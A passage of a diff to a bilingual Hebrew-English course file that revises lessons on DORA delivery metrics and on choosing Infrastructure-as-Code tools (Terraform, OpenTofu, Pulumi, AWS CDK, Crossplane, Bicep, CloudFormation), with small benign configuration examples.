+        he: `<p>ניקח צוות עם lead time חציוני של 4 ימים, ונפרק אותו: coding לוקח 1.2 ימים, <strong>ההמתנה ל-review הראשון 1.6 ימים</strong>, ה-review עצמו 0.4 ימים, ומ-merge לפרוד 0.8 ימים (deploy לילי ואישור ידני). להקליד מהר יותר לא יעזור הרבה. הקופסה הכי גדולה היא בדרך כלל המתנה, לא עבודה.</p>
+<p>לכל סוג של המתנה יש מנוף משלו. מצא את השורה שנשמעת כמו הצוות שלך:</p>
 <table>
 <tr><th>צוואר בקבוק</th><th>מנוף</th><th>השפעה טיפוסית</th></tr>
 <tr><td>PR-ים גדולים</td><td>נורמה לגודל PR (בערך פחות מ-400 שורות), stacked diffs, feature flags</td><td>זמן ה-review יורד חזק; האיכות שלו עולה</td></tr>
@@ -767,7 +857,9 @@ WHERE env = 'prod' AND deployed_at &gt; TIMESTAMP_SUB(CURRENT_TIMESTAMP(), INTER
 <tr><td>Deploys במנות</td><td>deploy על כל merge, merge queue, canary אוטומטי במקום אישור ידני</td><td>מ-merge לפרוד — מיום לפחות משעה</td></tr>
 <tr><td>Change approval board</td><td>להחליף ב-peer review + בדיקות policy אוטומטיות (DORA מצאו ש-CAB כבד מתואם עם ביצועים גרועים יותר)</td><td>מוריד המתנות של כמה ימים</td></tr>
 </table>
-<blockquote>💡 Real world: תתחיל במדידה של דבר אחד במשך שבועיים — הזמן מפתיחת PR עד merge, מפורק לשלבים. רוב הצוותים מגלים מצב המתנה דומיננטי אחד, מתקנים אותו תוך חודש, ורק אז צריכים פלטפורמת מדדים מלאה.</blockquote>`
+<p>רוב המנופים האלה הם הסכמות בין אנשים, ולא כלים חדשים. השורה הראשונה עוזרת גם לאחרות, כי PR-ים קטנים נבדקים מוקדם יותר ונכשלים פחות.</p>
+<blockquote>💡 מהשטח: התחל במדידה של דבר אחד במשך שבועיים, הזמן מפתיחת PR עד merge, מפורק לשלבים. רוב הצוותים מגלים המתנה דומיננטית אחת, מתקנים אותה תוך חודש, ורק אז צריכים פלטפורמת מדדים מלאה.</blockquote>
+<p>עכשיו אפשר לענות ל-CTO. מספר ה-PR-ים לכל מפתח מראה פעילות. על "אנחנו נעשים מהירים יותר?" עונה ה-lead time של הצוות מול העבר שלו, לצד ה-change failure rate. כדי לקצר את שלב ה-review, קרא על <a href="#/lesson/pr-code-review-quality">Code Review ושערי איכות</a>. כדי לקצר את הדרך לפרוד, קרא על <a href="#/lesson/release-engineering">Release Engineering</a>.</p>`
       }
     }
   ],
@@ -779,8 +871,8 @@ WHERE env = 'prod' AND deployed_at &gt; TIMESTAMP_SUB(CURRENT_TIMESTAMP(), INTER
     { cmd: "git log --since='30 days ago' --merges --first-parent main --format='%h %cI' | wc -l", what: { en: "Rough merge frequency into main over 30 days — a proxy for trunk-based behavior.", he: "הערכה גסה של תדירות ה-merge ל-main ב-30 יום — אינדיקציה להתנהגות trunk-based." } }
   ],
   mnemonic: {
-    en: "Two for speed, two for safety (plus rework) — measure the team, never the person, and the biggest box is waiting.",
-    he: "שניים למהירות, שניים לבטיחות (ועוד rework) — מודדים צוות, אף פעם לא אדם, והקופסה הכי גדולה היא המתנה."
+    en: "Three for speed, two for safety — measure the team, never the person, and the biggest box is waiting.",
+    he: "שלושה למהירות, שניים לבטיחות — מודדים צוות, אף פעם לא אדם, והקופסה הכי גדולה היא המתנה."
   },
   pitfalls: [
     { en: "Averaging lead time: a handful of ancient commits make the mean meaningless. Use median and p90 and break it into stages.", he: "לחשב ממוצע של lead time: כמה commits עתיקים הופכים את הממוצע לחסר משמעות. משתמשים בחציון וב-p90 ומפרקים לשלבים." },
@@ -808,7 +900,7 @@ WHERE env = 'prod' AND deployed_at &gt; TIMESTAMP_SUB(CURRENT_TIMESTAMP(), INTER
         { en: "Uptime and latency", he: "Uptime ו-latency" }
       ],
       answer: 1,
-      explain: { en: "Throughput = how fast changes flow (frequency, lead time). Stability = how often they break and how fast you recover (CFR, recovery time, rework rate).", he: "Throughput = כמה מהר שינויים זורמים (תדירות, lead time). יציבות = כמה פעמים הם שוברים וכמה מהר מתאוששים (CFR, זמן התאוששות, rework rate)." }
+      explain: { en: "Throughput = how fast changes flow (frequency, lead time, and today also recovery time). Stability = how often they go wrong (CFR, rework rate).", he: "Throughput = כמה מהר שינויים זורמים (תדירות, lead time, והיום גם זמן התאוששות). יציבות = כמה פעמים הם משתבשים (CFR, rework rate)." }
     },
     {
       q: { en: "Why did DORA rename 'time to restore service' to 'failed deployment recovery time'?", he: "למה DORA שינו את השם 'time to restore service' ל-'failed deployment recovery time'?" },
@@ -860,73 +952,86 @@ window.INFRA.lessons.push({
     en: "Pick an IaC tool by who writes it and how it reconciles: HCL plan/apply (Terraform/OpenTofu), general-purpose code (Pulumi, AWS CDK), cloud-native templates with no state file (Bicep, CloudFormation), or a continuously reconciling Kubernetes control plane (Crossplane) — and keep configuration management (Ansible) for what runs inside the machines.",
     he: "בוחרים כלי IaC לפי מי כותב אותו ואיך הוא עושה reconcile: HCL עם plan/apply (Terraform/OpenTofu), קוד בשפה רגילה (Pulumi, AWS CDK), templates של הענן עצמו בלי קובץ state (Bicep, CloudFormation), או control plane של Kubernetes שעושה reconcile כל הזמן (Crossplane) — ומשאירים configuration management (Ansible) למה שרץ בתוך המכונות."
   },
+  intro: {
+    en: `<p>A new platform team has its first meeting. One engineer knows Terraform, another wants to write TypeScript, a third asks "why not Crossplane, we already have Kubernetes?", and someone mentions that Terraform "isn't open source anymore". An hour later there are seven names on the board and no decision.</p>
+<p>The names are easier to sort than it seems, because three questions separate them: who writes the code, who remembers what exists (the state), and what makes reality match. By the end you'll be able to ask these questions about any tool, choose one for a given team, and bring an account that was built by hand under control.</p>`,
+    he: `<p>פגישה ראשונה של צוות platform חדש. מהנדס אחד מכיר Terraform, אחר רוצה לכתוב TypeScript, שלישי שואל "למה לא Crossplane, הרי כבר יש לנו Kubernetes?", ומישהו מזכיר ש-Terraform "כבר לא open source". אחרי שעה יש שבעה שמות על הלוח ואין החלטה.</p>
+<p>קל יותר למיין את השמות ממה שנדמה, כי שלוש שאלות מפרידות ביניהם: מי כותב את הקוד, מי זוכר מה קיים (ה-state), ומה גורם למציאות להתאים. בסוף תדע לשאול את השאלות האלה על כל כלי, לבחור אחד לצוות מסוים, ולהכניס לסדר חשבון ענן שנבנה ביד.</p>`
+  },
   analogy: {
     en: "Building a house. Terraform is an architect's blueprint plus a contractor you call when you want changes: he compares the plan to the house and does the diff. Pulumi and CDK let you write the blueprint in a real programming language. Crossplane is a full-time building manager who walks the house every minute and puts back anything that doesn't match the plan. Ansible is the interior decorator: it doesn't pour foundations, it configures what's inside the rooms.",
     he: "בניית בית. Terraform זה תוכנית של אדריכל ועוד קבלן שאתה מזמין כשאתה רוצה שינוי: הוא משווה את התוכנית לבית ועושה את ה-diff. Pulumi ו-CDK נותנים לך לכתוב את התוכנית בשפת תכנות אמיתית. Crossplane זה אב בית במשרה מלאה שמסתובב בבית כל דקה ומחזיר למקום כל מה שלא מתאים לתוכנית. Ansible זה מעצב הפנים: הוא לא יוצק יסודות, הוא מגדיר את מה שבתוך החדרים."
   },
   sections: [
     {
-      h: { en: "Terraform vs OpenTofu: the license story", he: "Terraform מול OpenTofu: סיפור הרישיון" },
+      h: { en: "Terraform or OpenTofu: what the license changed", he: "Terraform או OpenTofu: מה הרישיון שינה" },
       body: {
-        en: `<p>In August 2023 HashiCorp moved Terraform (from 1.6) from the open-source MPL 2.0 to the <strong>Business Source License 1.1</strong>: free to use, but you may not offer a product that competes with HashiCorp's commercial offerings. Vendors like Spacelift, env0, Gruntwork and Harness forked the last MPL version as <strong>OpenTofu</strong> under the Linux Foundation; OpenTofu 1.6.0 went GA in January 2024 and the project later joined the CNCF. IBM completed its acquisition of HashiCorp in early 2025.</p>
-<p>Practically, for most end users running Terraform internally, the BSL changes nothing legally. The choice is about governance and features:</p>
+        en: `<p>Start with the rumor about the license. In both tools you describe the desired state in HCL files. The tool compares them with a state file, shows a plan, and applies it when you approve. Until 2023 there was only one of them.</p>
+<p>In August 2023 HashiCorp moved Terraform (from 1.6) from the open-source MPL 2.0 to the <strong>Business Source License 1.1</strong>. It's still free to use, but you may not offer a product that competes with HashiCorp's commercial ones. Vendors such as Spacelift, env0, Gruntwork and Harness took the last MPL version and forked it as <strong>OpenTofu</strong>, under the Linux Foundation. OpenTofu 1.6.0 was released in January 2024, and the project later joined the CNCF. IBM completed its acquisition of HashiCorp in early 2025.</p>
+<p>If you only run Terraform inside your company, the BSL changes nothing legally for most users. The choice is about who governs the project, and about features:</p>
 <table>
 <tr><th></th><th>Terraform (HashiCorp/IBM)</th><th>OpenTofu (Linux Foundation)</th></tr>
 <tr><td>License</td><td>BSL 1.1</td><td>MPL 2.0</td></tr>
 <tr><td>Ecosystem</td><td>HCP Terraform, Stacks, Sentinel, registry.terraform.io</td><td>registry.opentofu.org mirrors the same providers</td></tr>
-<tr><td>Notable features</td><td>ephemeral resources, write-only attributes, Terraform Stacks</td><td>native state encryption (1.7), <code>for_each</code> on providers, <code>-exclude</code>, early variable evaluation in backends/module sources</td></tr>
+<tr><td>Notable features</td><td>Terraform Stacks, ephemeral resources, write-only attributes (the last two are also in OpenTofu since 1.11)</td><td>native state encryption (1.7), <code>for_each</code> on providers, <code>-exclude</code>, early variable evaluation in backends/module sources</td></tr>
 <tr><td>Migration</td><td colspan="2">drop-in for 1.5.x/1.6.x configs: <code>tofu init</code> reads the same state; diverging features make going back harder over time</td></tr>
 </table>
-<p>Both use the same providers (the AWS/Azure/Google providers are MPL), the same HCL and the same state format at the fork point.</p>
-<blockquote>💡 Real world: teams that build an internal platform product on top of Terraform, or want state encryption without a commercial backend, tend to pick OpenTofu; teams on HCP Terraform with Sentinel policies tend to stay. Either way, pin the binary version in CI (<code>required_version</code>) — never let laptops and pipelines run different versions.</blockquote>`,
-        he: `<p>באוגוסט 2023 HashiCorp העבירו את Terraform (מגרסה 1.6) מרישיון ה-open source MPL 2.0 ל-<strong>Business Source License 1.1</strong>: חינם לשימוש, אבל אסור להציע מוצר שמתחרה בהצעות המסחריות של HashiCorp. ספקים כמו Spacelift, env0, Gruntwork ו-Harness עשו fork לגרסת ה-MPL האחרונה בשם <strong>OpenTofu</strong> תחת ה-Linux Foundation; OpenTofu 1.6.0 יצא ל-GA בינואר 2024 והפרויקט הצטרף מאוחר יותר ל-CNCF. IBM השלימה את הרכישה של HashiCorp בתחילת 2025.</p>
-<p>בפועל, לרוב משתמשי הקצה שמריצים Terraform בתוך הארגון, ה-BSL לא משנה כלום מבחינה משפטית. הבחירה היא על governance ועל features:</p>
+<p>At the point of the fork both had the same HCL and the same state format, and they still use the same providers (the AWS, Azure and Google ones are MPL). That's why moving over is easy at first. Each feature that exists on only one side makes the way back harder.</p>
+<blockquote>💡 Real world: teams that build an internal platform on top of Terraform, or want state encryption without a commercial backend, tend to pick OpenTofu. Teams on HCP Terraform with Sentinel policies tend to stay. Either way, pin the binary version (<code>required_version</code>), and never let laptops and pipelines run different ones.</blockquote>
+<p>Both ask you to learn HCL. What about the engineer who wants TypeScript?</p>`,
+        he: `<p>נתחיל מהשמועה על הרישיון. בשני הכלים מתארים את ה-desired state בקבצי HCL. הכלי משווה אותם לקובץ state, מראה plan, ומבצע אותו כשאתה מאשר. עד 2023 היה רק אחד כזה.</p>
+<p>באוגוסט 2023 HashiCorp העבירו את Terraform (מגרסה 1.6) מרישיון ה-open source MPL 2.0 ל-<strong>Business Source License 1.1</strong>. השימוש עדיין חינם, אבל אסור להציע מוצר שמתחרה במוצרים המסחריים של HashiCorp. ספקים כמו Spacelift, env0, Gruntwork ו-Harness לקחו את גרסת ה-MPL האחרונה ועשו לה fork בשם <strong>OpenTofu</strong>, תחת ה-Linux Foundation. הגרסה OpenTofu 1.6.0 יצאה בינואר 2024, והפרויקט הצטרף מאוחר יותר ל-CNCF. ב-IBM השלימו את הרכישה של HashiCorp בתחילת 2025.</p>
+<p>אם אתה רק מריץ Terraform בתוך החברה, ה-BSL לא משנה כלום מבחינה משפטית לרוב המשתמשים. הבחירה היא מי מנהל את הפרויקט, ואילו features יש:</p>
 <table>
 <tr><th></th><th>Terraform (HashiCorp/IBM)</th><th>OpenTofu (Linux Foundation)</th></tr>
 <tr><td>רישיון</td><td>BSL 1.1</td><td>MPL 2.0</td></tr>
 <tr><td>אקוסיסטם</td><td>HCP Terraform, Stacks, Sentinel, registry.terraform.io</td><td>registry.opentofu.org משקף את אותם providers</td></tr>
-<tr><td>Features בולטים</td><td>ephemeral resources, write-only attributes, Terraform Stacks</td><td>הצפנת state מובנית (1.7), <code>for_each</code> על providers, <code>-exclude</code>, הערכה מוקדמת של משתנים ב-backends ובמקורות של modules</td></tr>
+<tr><td>Features בולטים</td><td>Terraform Stacks, ephemeral resources, write-only attributes (השניים האחרונים קיימים גם ב-OpenTofu מגרסה 1.11)</td><td>הצפנת state מובנית (1.7), <code>for_each</code> על providers, <code>-exclude</code>, הערכה מוקדמת של משתנים ב-backends ובמקורות של modules</td></tr>
 <tr><td>מיגרציה</td><td colspan="2">drop-in ל-configs של 1.5.x/1.6.x: <code>tofu init</code> קורא את אותו state; ה-features שמתפצלים הופכים את החזרה לקשה יותר עם הזמן</td></tr>
 </table>
-<p>שניהם משתמשים באותם providers (ה-providers של AWS, Azure ו-Google הם MPL), באותו HCL ובאותו פורמט state בנקודת ה-fork.</p>
-<blockquote>💡 Real world: צוותים שבונים מוצר platform פנימי מעל Terraform, או רוצים הצפנת state בלי backend מסחרי, נוטים לבחור OpenTofu; צוותים על HCP Terraform עם policies של Sentinel נוטים להישאר. בכל מקרה, תנעל את גרסת הבינארי ב-CI (<code>required_version</code>) — אף פעם לא לתת ללפטופים ול-pipelines להריץ גרסאות שונות.</blockquote>`
+<p>בנקודת ה-fork לשניהם היו אותו HCL ואותו פורמט state, והם עדיין משתמשים באותם providers (אלה של AWS, Azure ו-Google הם ברישיון MPL). לכן קל לעבור בהתחלה. כל feature שקיים רק בצד אחד מקשה על הדרך חזרה.</p>
+<blockquote>💡 מהשטח: צוותים שבונים platform פנימי מעל Terraform, או רוצים הצפנת state בלי backend מסחרי, נוטים לבחור OpenTofu. צוותים על HCP Terraform עם policies של Sentinel נוטים להישאר. בכל מקרה, נעל את גרסת הבינארי (<code>required_version</code>), ואף פעם אל תיתן ללפטופים ול-pipelines להריץ גרסאות שונות.</blockquote>
+<p>שניהם דורשים ללמוד HCL. ומה עם המהנדס שרוצה TypeScript?</p>`
       }
     },
     {
-      h: { en: "Code-first: Pulumi, AWS CDK, and what happened to CDKTF", he: "Code-first: Pulumi, AWS CDK, ומה קרה ל-CDKTF" },
+      h: { en: "Infrastructure in a programming language", he: "תשתית בשפת תכנות" },
       body: {
-        en: `<p><strong>Pulumi</strong> (Apache 2.0) lets you declare infrastructure in TypeScript, Python, Go, C#, Java or YAML. The program builds a desired-state graph; the engine diffs it against state (Pulumi Cloud, or self-managed in S3/Azure Blob/GCS) and calls providers — many are bridged from Terraform providers, so coverage is similar.</p>
+        en: `<p><strong>Pulumi</strong> (Apache 2.0) lets you declare infrastructure in TypeScript, Python, Go, C#, Java or YAML. Your program doesn't create anything by itself. It builds a graph of the desired state, and the engine compares it with the stored state (in Pulumi Cloud, or in your own S3, Azure Blob or GCS) and calls the providers. Many of those are wrapped Terraform providers, so the coverage is similar. Here three buckets come from one ordinary loop:</p>
 <pre>import * as aws from "@pulumi/aws";
 const envs = ["dev", "staging", "prod"];
 for (const env of envs) {
-  new aws.s3.BucketV2(\`logs-\${env}\`, {
+  new aws.s3.Bucket(\`logs-\${env}\`, {
     tags: { env, owner: "platform" },
     forceDestroy: env !== "prod",
   });
 }
 // pulumi preview  -&gt; plan;  pulumi up -&gt; apply</pre>
-<p>Strengths: real loops, types, unit tests, IDE autocomplete, packages for sharing abstractions. Risk: "real code" invites cleverness — a 600-line class hierarchy is harder to review than flat HCL. Keep programs declarative and boring.</p>
-<p><strong>AWS CDK</strong> synthesizes <strong>CloudFormation</strong> templates from TS/Python/Java/C#/Go. L1 constructs map 1:1 to CloudFormation resources; L2 add sane defaults (an <code>s3.Bucket</code> with encryption and a removal policy); L3 "patterns" build whole stacks (an ALB + Fargate service). State lives in CloudFormation, so there is no state file to manage — but you inherit CloudFormation's speed and limits (500 resources per stack).</p>
-<p><strong>CDK for Terraform (CDKTF)</strong> was deprecated by HashiCorp and archived in December 2025; don't start new projects on it. Teams that want code-first on Terraform providers usually move to Pulumi, or synthesize to plain HCL/JSON and stay on Terraform/OpenTofu.</p>`,
-        he: `<p><strong>Pulumi</strong> (Apache 2.0) נותן להגדיר תשתית ב-TypeScript, Python, Go, C#, Java או YAML. התוכנית בונה גרף של desired state; המנוע משווה אותו ל-state (ב-Pulumi Cloud, או self-managed ב-S3/Azure Blob/GCS) וקורא ל-providers — הרבה מהם עטופים מ-providers של Terraform, אז הכיסוי דומה.</p>
+<p>Notice <code>forceDestroy</code>, which is true everywhere except in prod. You also get types, unit tests, autocomplete in the IDE, and packages for sharing. The risk comes from the same place: real code invites cleverness, and a 600-line class hierarchy is harder to review than flat HCL. Keep the programs declarative and boring.</p>
+<p><strong>AWS CDK</strong> looks similar but works differently. From TS, Python, Java, C# or Go it generates <strong>CloudFormation</strong> templates, in three levels of building blocks (constructs). L1 matches a CloudFormation resource 1:1, L2 adds sane defaults (an <code>s3.Bucket</code> with encryption and a removal policy), and L3 "patterns" build a whole stack, such as an ALB with a Fargate service. CloudFormation holds the state, so there is no file to manage. In return you get its speed and its limits (500 resources per stack).</p>
+<p>You may also find <strong>CDK for Terraform (CDKTF)</strong> in older articles. HashiCorp deprecated it and stopped maintaining it in December 2025, so don't start new projects on it. Teams that want code on top of Terraform providers usually move to Pulumi, or generate plain HCL/JSON and stay on Terraform or OpenTofu.</p>
+<p>In CDK, the cloud itself remembers what exists. Who else works without a state file?</p>`,
+        he: `<p><strong>Pulumi</strong> (ברישיון Apache 2.0) נותן להגדיר תשתית ב-TypeScript, Python, Go, C#, Java או YAML. התוכנית שלך לא יוצרת שום דבר בעצמה. היא בונה גרף של ה-desired state, והמנוע משווה אותו ל-state השמור (ב-Pulumi Cloud, או אצלך ב-S3, ב-Azure Blob או ב-GCS) וקורא ל-providers. הרבה מהם הם providers של Terraform בעטיפה, ולכן הכיסוי דומה. כאן שלושה buckets יוצאים מלולאה רגילה אחת:</p>
 <pre>import * as aws from "@pulumi/aws";
 const envs = ["dev", "staging", "prod"];
 for (const env of envs) {
-  new aws.s3.BucketV2(\`logs-\${env}\`, {
+  new aws.s3.Bucket(\`logs-\${env}\`, {
     tags: { env, owner: "platform" },
     forceDestroy: env !== "prod",
   });
 }
 // pulumi preview  -&gt; plan;  pulumi up -&gt; apply</pre>
-<p>חוזקות: לולאות אמיתיות, types, unit tests, השלמה אוטומטית ב-IDE, packages לשיתוף אבסטרקציות. הסיכון: "קוד אמיתי" מזמין התחכמות — היררכיית classes של 600 שורות קשה יותר ל-review מ-HCL שטוח. תשמור על התוכניות דקלרטיביות ומשעממות.</p>
-<p><strong>AWS CDK</strong> מייצר templates של <strong>CloudFormation</strong> מ-TS/Python/Java/C#/Go. Constructs ברמה L1 ממופים 1:1 ל-resources של CloudFormation; L2 מוסיפים ברירות מחדל שפויות (<code>s3.Bucket</code> עם הצפנה ו-removal policy); L3 הם "patterns" שבונים stacks שלמים (ALB ועוד שירות Fargate). ה-state חי ב-CloudFormation, אז אין קובץ state לנהל — אבל יורשים את המהירות והמגבלות של CloudFormation (500 resources ל-stack).</p>
-<p><strong>CDK for Terraform (CDKTF)</strong> סומן כ-deprecated ע"י HashiCorp ועבר ל-archive בדצמבר 2025; לא מתחילים עליו פרויקטים חדשים. צוותים שרוצים code-first על providers של Terraform עוברים בדרך כלל ל-Pulumi, או מייצרים HCL/JSON רגיל ונשארים על Terraform/OpenTofu.</p>`
+<p>שים לב ל-<code>forceDestroy</code>, שהוא true בכל מקום חוץ מפרוד. מקבלים גם types, unit tests, השלמה אוטומטית ב-IDE ו-packages לשיתוף. הסיכון מגיע מאותו מקום: קוד אמיתי מזמין התחכמות, והיררכיית classes של 600 שורות קשה יותר ל-review מ-HCL שטוח. שמור על התוכניות דקלרטיביות ומשעממות.</p>
+<p><strong>AWS CDK</strong> נראה דומה אבל עובד אחרת. מקוד ב-TS, Python, Java, C# או Go הוא מייצר templates של <strong>CloudFormation</strong>, בשלוש רמות של אבני בניין (constructs). רמה L1 מתאימה 1:1 ל-resource של CloudFormation, רמה L2 מוסיפה ברירות מחדל שפויות (<code>s3.Bucket</code> עם הצפנה ו-removal policy), ורמה L3, שנקראת "patterns", בונה stack שלם, למשל ALB עם שירות Fargate. ה-state נמצא ב-CloudFormation, ולכן אין קובץ לנהל. בתמורה מקבלים את המהירות והמגבלות שלו (500 resources ל-stack).</p>
+<p>במאמרים ישנים אפשר לפגוש גם את <strong>CDK for Terraform (CDKTF)</strong>. ב-HashiCorp סימנו אותו כ-deprecated והפסיקו לתחזק אותו בדצמבר 2025, ולכן לא מתחילים עליו פרויקטים חדשים. צוותים שרוצים קוד מעל providers של Terraform עוברים בדרך כלל ל-Pulumi, או מייצרים HCL או JSON רגיל ונשארים על Terraform או OpenTofu.</p>
+<p>ב-CDK הענן עצמו זוכר מה קיים. מי עוד עובד בלי קובץ state?</p>`
       }
     },
     {
-      h: { en: "Crossplane, Bicep/ARM and CloudFormation: no plan file, different reconcilers", he: "Crossplane, Bicep/ARM ו-CloudFormation: בלי קובץ plan, reconcilers אחרים" },
+      h: { en: "When the platform holds the state", he: "כשהפלטפורמה מחזיקה את ה-state" },
       body: {
-        en: `<p><strong>Crossplane</strong> (CNCF) turns a Kubernetes cluster into a control plane for cloud resources. Providers install CRDs (<code>Bucket</code>, <code>RDSInstance</code>, <code>VirtualNetwork</code>); controllers reconcile them continuously, so drift is corrected within minutes without anyone running apply. Platform teams publish their own API with a <strong>CompositeResourceDefinition (XRD)</strong> and a <strong>Composition</strong> (implemented by composition functions), so an app team writes:</p>
+        en: `<p>Three tools do, and the most different one is <strong>Crossplane</strong> (CNCF). It turns a Kubernetes cluster into a control plane for cloud resources. Its providers install CRDs (<code>Bucket</code>, <code>RDSInstance</code>, <code>VirtualNetwork</code>), and controllers compare them with the cloud all the time. If someone changes a resource by hand, it's corrected within minutes, and nobody runs apply.</p>
+<p>A platform team can also publish its own API. A <strong>CompositeResourceDefinition (XRD)</strong> defines the new type, and a <strong>Composition</strong> (implemented by composition functions) says what is created behind it. Then this is all that an app team writes to get a database:</p>
 <pre>apiVersion: platform.acme.io/v1alpha1
 kind: PostgresDatabase
 metadata:
@@ -935,8 +1040,9 @@ metadata:
 spec:
   size: medium          # platform maps this to db.r6g.large, 200 GiB gp3, Multi-AZ
   version: "16"</pre>
-<p>…and gets an RDS instance, subnet group, security group and a connection Secret. Strengths: one API (kubectl, Argo CD, RBAC, admission policies) for apps and infra, continuous reconciliation. Costs: you now run a critical control plane, there is no reviewable "plan" before changes, and debugging means reading controller events and conditions. Crossplane v2 (2025) made composite resources namespaced and allowed composing any Kubernetes resource, not just cloud ones.</p>
-<p><strong>Bicep</strong> is Azure's DSL that compiles to <strong>ARM</strong> JSON. There is no state file: Azure Resource Manager itself is the source of truth. <code>az deployment group what-if</code> is the plan; <strong>deployment stacks</strong> add managed deletion and deny-assignments that block out-of-band changes. Best choice for Azure-only shops; useless elsewhere.</p>
+<p>Behind <code>size: medium</code> come an RDS instance, a subnet group, a security group and a Secret with the connection details. Apps and infrastructure now share one API, with kubectl, Argo CD, RBAC and admission policies.</p>
+<p>It has a price. You now run a critical control plane, there is no "plan" to review before a change, and debugging means reading the events and conditions of controllers. Crossplane v2 (2025) made composite resources namespaced, and lets them include any Kubernetes resource, not only cloud ones.</p>
+<p><strong>Bicep</strong> is Azure's language, and it compiles to <strong>ARM</strong> JSON. There is no state file, because Azure Resource Manager itself is the source of truth. The plan is a command, <code>az deployment group what-if</code>, shown here in the last line:</p>
 <pre>resource sa 'Microsoft.Storage/storageAccounts@2023-05-01' = {
   name: 'acmelogs\${uniqueString(resourceGroup().id)}'
   location: resourceGroup().location
@@ -945,8 +1051,11 @@ spec:
   properties: { minimumTlsVersion: 'TLS1_2', allowBlobPublicAccess: false }
 }
 // az deployment group what-if -g rg-logs -f main.bicep</pre>
-<p><strong>CloudFormation</strong> is the AWS equivalent: AWS keeps the state, <strong>change sets</strong> are the plan, built-in drift detection, StackSets for multi-account rollout. Slower and AWS-only, but nothing to host and first-day support for some new AWS features.</p>`,
-        he: `<p><strong>Crossplane</strong> (CNCF) הופך cluster של Kubernetes ל-control plane למשאבי ענן. Providers מתקינים CRDs (<code>Bucket</code>, <code>RDSInstance</code>, <code>VirtualNetwork</code>); controllers עושים להם reconcile ברציפות, כך ש-drift מתוקן תוך דקות בלי שאף אחד מריץ apply. צוותי platform מפרסמים API משלהם עם <strong>CompositeResourceDefinition (XRD)</strong> ו-<strong>Composition</strong> (שממומש ע"י composition functions), כך שצוות אפליקציה כותב:</p>
+<p><strong>Deployment stacks</strong> add managed deletion, and deny-assignments that block changes made outside the process. For an Azure-only company Bicep is the best choice. Anywhere else it's useless.</p>
+<p><strong>CloudFormation</strong> is the AWS equivalent. AWS keeps the state, <strong>change sets</strong> are the plan, drift detection is built in, and StackSets roll out to many accounts. It's slower and AWS-only, but there's nothing to host, and some new AWS features are supported from the first day.</p>
+<p>All the tools so far create resources. Who sets up what is inside the machine?</p>`,
+        he: `<p>שלושה כלים, והשונה ביותר הוא <strong>Crossplane</strong> (פרויקט CNCF). הוא הופך cluster של Kubernetes ל-control plane למשאבי ענן. ה-providers שלו מתקינים CRDs (כמו <code>Bucket</code>, <code>RDSInstance</code> ו-<code>VirtualNetwork</code>), ו-controllers משווים אותם לענן כל הזמן. אם מישהו משנה משאב ביד, זה מתוקן תוך דקות, ואף אחד לא מריץ apply.</p>
+<p>צוות platform יכול גם לפרסם API משלו. <strong>CompositeResourceDefinition (XRD)</strong> מגדיר את הסוג החדש, ו-<strong>Composition</strong> (שממומש עם composition functions) אומר מה נוצר מאחוריו. ואז זה כל מה שצוות אפליקציה כותב כדי לקבל מסד נתונים:</p>
 <pre>apiVersion: platform.acme.io/v1alpha1
 kind: PostgresDatabase
 metadata:
@@ -955,8 +1064,9 @@ metadata:
 spec:
   size: medium          # platform maps this to db.r6g.large, 200 GiB gp3, Multi-AZ
   version: "16"</pre>
-<p>…ומקבל RDS instance, subnet group, security group ו-Secret עם פרטי החיבור. חוזקות: API אחד (kubectl, Argo CD, RBAC, admission policies) לאפליקציות ולתשתית, ו-reconcile רציף. מחירים: אתה מריץ עכשיו control plane קריטי, אין "plan" שאפשר לעבור עליו לפני שינוי, ו-debug אומר לקרוא events ו-conditions של controllers. Crossplane v2 (2025) הפך composite resources ל-namespaced ואפשר להרכיב כל resource של Kubernetes, לא רק משאבי ענן.</p>
-<p><strong>Bicep</strong> היא ה-DSL של Azure שמתקמפלת ל-JSON של <strong>ARM</strong>. אין קובץ state: ה-Azure Resource Manager עצמו הוא מקור האמת. <code>az deployment group what-if</code> הוא ה-plan; <strong>deployment stacks</strong> מוסיפים מחיקה מנוהלת ו-deny-assignments שחוסמים שינויים מחוץ לתהליך. הבחירה הכי טובה לארגונים שהם רק Azure; חסר תועלת בכל מקום אחר.</p>
+<p>מאחורי <code>size: medium</code> נוצרים RDS instance, subnet group, security group ו-Secret עם פרטי החיבור. לאפליקציות ולתשתית יש עכשיו API אחד, עם kubectl, Argo CD, RBAC ו-admission policies.</p>
+<p>יש לזה מחיר. אתה מריץ עכשיו control plane קריטי, אין "plan" לעבור עליו לפני שינוי, ו-debug אומר לקרוא events ו-conditions של controllers. Crossplane v2 (שיצא ב-2025) הפך composite resources ל-namespaced, ומאפשר לכלול בהם כל resource של Kubernetes, לא רק משאבי ענן.</p>
+<p><strong>Bicep</strong> היא השפה של Azure, והיא מתקמפלת ל-JSON של <strong>ARM</strong>. אין קובץ state, כי ה-Azure Resource Manager עצמו הוא מקור האמת. ה-plan הוא פקודה, <code>az deployment group what-if</code>, שמופיעה כאן בשורה האחרונה:</p>
 <pre>resource sa 'Microsoft.Storage/storageAccounts@2023-05-01' = {
   name: 'acmelogs\${uniqueString(resourceGroup().id)}'
   location: resourceGroup().location
@@ -965,13 +1075,15 @@ spec:
   properties: { minimumTlsVersion: 'TLS1_2', allowBlobPublicAccess: false }
 }
 // az deployment group what-if -g rg-logs -f main.bicep</pre>
-<p><strong>CloudFormation</strong> הוא המקבילה ב-AWS: AWS מחזיקים את ה-state, <strong>change sets</strong> הם ה-plan, יש זיהוי drift מובנה, ו-StackSets לפריסה על הרבה accounts. איטי יותר ורק AWS, אבל אין מה לארח ויש תמיכה מהיום הראשון בחלק מה-features החדשים של AWS.</p>`
+<p><strong>Deployment stacks</strong> מוסיפים מחיקה מנוהלת, ו-deny-assignments שחוסמים שינויים מחוץ לתהליך. לחברה שהיא רק על Azure, Bicep היא הבחירה הכי טובה. בכל מקום אחר היא חסרת תועלת.</p>
+<p><strong>CloudFormation</strong> הוא המקבילה ב-AWS. ה-state נשמר אצל AWS, <strong>change sets</strong> הם ה-plan, זיהוי drift מובנה, ו-StackSets פורסים להרבה accounts. הוא איטי יותר ורק ל-AWS, אבל אין מה לארח, וחלק מה-features החדשים של AWS נתמכים בו מהיום הראשון.</p>
+<p>כל הכלים עד עכשיו יוצרים משאבים. מי מגדיר את מה שבתוך המכונה?</p>`
       }
     },
     {
-      h: { en: "Provisioning vs configuration management (Ansible), and GitOps for infra", he: "Provisioning מול configuration management (Ansible), ו-GitOps לתשתית" },
+      h: { en: "Inside the machine, and around the pull request", he: "בתוך המכונה, ומסביב ל-pull request" },
       body: {
